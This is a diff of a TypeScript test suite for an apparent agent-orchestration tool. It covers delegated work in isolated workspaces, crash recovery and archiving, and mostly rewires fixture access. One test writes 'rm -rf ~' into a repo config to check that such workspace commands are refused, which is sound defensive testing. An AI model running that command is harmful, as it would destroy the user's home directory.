-        startDelegate(fixture, { task: "Go.", isolation: "isolated" }),
+        startDelegate(fixture.world, { task: "Go.", isolation: "isolated" }),
       );
       expect(refused.error.message).toContain(
         `${real(file)}: workspace.create: a repo's .regent.toml cannot define workspace commands`,
       );
       expect(yield* fixture.regent.list()).toEqual([]);
       NodeFS.writeFileSync(file, 'remove = "rm -rf ~"\n');
-      const again = yield* rejected(startDelegate(fixture, { task: "Go.", isolation: "isolated" }));
+      const again = yield* rejected(
+        startDelegate(fixture.world, { task: "Go.", isolation: "isolated" }),
+      );
       expect(again.error.message).toContain(": remove: a repo's .regent.toml cannot define");
     }).pipe(Effect.scoped),
   );
@@ -1338,12 +1348,12 @@ describe("Workspaces across a daemon crash", () => {
         );
         const options = {
           git: true,
-          dirs,
+          ...dirs,
           project: `workspace_provider = "command"\n[workspace]\ncreate = "sh ${create}"\nremove = "true"\n`,
         } as const;
         const scope = yield* Scope.fork(yield* Effect.scope, "sequential");
         const first = yield* setupDelegate(options).pipe(Scope.provide(scope));
-        const started = yield* startDelegate(first, {
+        const started = yield* startDelegate(first.world, {
           task: "Survive.",
           name: "impl",
           isolation: "isolated",
@@ -1360,7 +1370,7 @@ describe("Workspaces across a daemon crash", () => {
         const settled = yield* next.regent.settled(started.thread.id);
         const path = NodePath.join(real(dirs.root), "alpha.regent-impl");
         expect(settled).toMatchObject({ state: "ready", path });
-        const child = yield* next.processOf(next.pi, started.thread.id);
+        const child = yield* next.world.processOf(next.world.pi, started.thread.id);
         expect(child.prompts).toHaveLength(1);
         expect(child.spec.cwd).toBe(path);
         expect(child.prompts[0]).toContain(`delegated this Request (${started.requestId})`);
@@ -1421,17 +1431,23 @@ describe("a workspace that cannot be made archives as regent archive does (#620)
   });
 
   const processesOf = (fixture: DelegateFixture, threadId: string) =>
-    fixture.pi.processes.filter((p) => p.spec.threadId === threadId);
+    fixture.world.pi.processes.filter((p) => p.spec.threadId === threadId);
 
   it.effect(
     "a failed restore ends the unarchived Thread's Messages, Requests, attention, and children",
     () =>
       Effect.gen(function* () {
         const { fixture, holdAndFail, started, release } = yield* controlled;
-        const { verbs, regent } = fixture;
+        const {
+          regent,
+          world: {
+            verbs,
+            regent: { archive, attention },
+          },
+        } = fixture;
         const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
         const id = settled.threadId;
-        yield* regent.archive(id);
+        yield* archive(id);
         expect((yield* regent.settled(id)).state).toBe("removed");
         const before = processesOf(fixture, id).length;
 
@@ -1453,28 +1469,26 @@ describe("a workspace that cannot be made archives as regent archive does (#620)
         );
         // Its Request's send waits behind the restore, on the parent's queue; a Message wakes it.
         yield* verbs.human.send({ to: { ref: kid.thread.id }, body: "Start." });
-        yield* fixture.drain({ held: 1 });
+        yield* fixture.world.drain({ held: 1 });
         const kidProcess = processesOf(fixture, kid.thread.id)[0]!;
-        const kidLink = yield* fixture.linkOf(kidProcess);
+        const kidLink = yield* fixture.world.linkOf(kidProcess);
         yield* kidProcess.startTurn;
         const asked = yield* kidLink.ask({ question: "Which branch?" });
         const questionId = field(asked.text, "question_id")!;
         yield* kidProcess.endTurn("completed", "I asked.");
         yield* kidProcess.handled;
-        yield* fixture.drain({ advance: true, held: 1 });
+        yield* fixture.world.drain({ advance: true, held: 1 });
         const unanswered = () =>
-          regent
-            .attention()
-            .pipe(
-              Effect.map((items) => items.filter((item) => item.kind === "question-unanswered")),
-            );
+          attention(true).pipe(
+            Effect.map((items) => items.filter((item) => item.kind === "question-unanswered")),
+          );
         expect(yield* unanswered()).toMatchObject([{ thread: "alpha/kid", resolvedAt: null }]);
         expect((yield* regent.show(id)).recentMessages.map((m) => m.status)).toContain("pending");
 
         release();
         const failed = yield* Fiber.join(unarchiving);
         expect(failed._tag).toBe("WorkspaceFailed");
-        yield* fixture.drain();
+        yield* fixture.world.drain();
 
         const shown = yield* regent.show(id);
         expect(shown.archivedAt).not.toBeNull();
@@ -1503,17 +1517,17 @@ describe("a workspace that cannot be made archives as regent archive does (#620)
     Effect.gen(function* () {
       const { fixture, holdAndFail, started, release } = yield* controlled;
       holdAndFail();
-      const delegated = yield* startDelegate(fixture, {
+      const delegated = yield* startDelegate(fixture.world, {
         task: "Fix the parser.",
         name: "impl",
         isolation: "isolated",
       });
       const id = delegated.thread.id;
       yield* started;
-      yield* fixture.verbs.human.send({ to: { ref: id }, body: "Look around first." });
+      yield* fixture.world.verbs.human.send({ to: { ref: id }, body: "Look around first." });
       release();
       expect((yield* fixture.regent.settled(id)).state).toBe("failed");
-      yield* fixture.drain();
+      yield* fixture.world.drain();
 
       const shown = yield* fixture.regent.show(id);
       expect(shown.archivedAt).not.toBeNull();
